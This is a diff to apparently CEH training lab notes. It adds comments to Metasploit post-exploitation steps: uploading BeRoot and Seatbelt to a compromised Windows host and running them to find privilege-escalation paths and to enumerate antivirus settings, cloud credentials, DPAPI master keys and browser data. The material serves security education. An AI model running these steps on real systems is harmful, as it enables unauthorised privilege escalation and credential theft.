@@ -130,20 +130,30 @@ exploit -j -z
 
 # Back to Metasploit
 sessions -i 1
+
+# Check user ID
 getuid
 
 # Copy "BeRoot" folder on Windows 11 "e:\CEH-Tools\CEHv12\Module 06 System Hacking\Privilege Escalation Tools\BeRoot" to Parrot Security "Desktop" folder.
 
 upload /home/attacker/Desktop/BeRoot/beRoot.exe
 shell
+
+# Displaying information about service names along with their permissions, keys, writable directories, locations, and other vital data.
 beRoot.exe
 
 # Copy "Seatbelt.exe" on Windows 11 "e:\CEH-Tools\CEHv12\Module 06 System Hacking\Github Tools\" to Parrot Security "Desktop" folder.
 
 upload /home/attacker/Desktop/Seatbelt.exe
 shell
+
+# Gather information about AMSIProviders, AntiVirus, AppLocker etc.
 Seatbelt.exe -group=system
+
+# Gather information about ChromiumPresence, CloudCredentials, CloudSyncProviders, CredEnum, dir, DpapiMasterKeys etc.
 Seatbelt.exe -group=user
+
+# gather information about ChromiumBookmarks, ChromiumHistory, ExplicitLogonEvents, FileInfo etc.
 Seatbelt.exe -group=misc
 exit
 ```
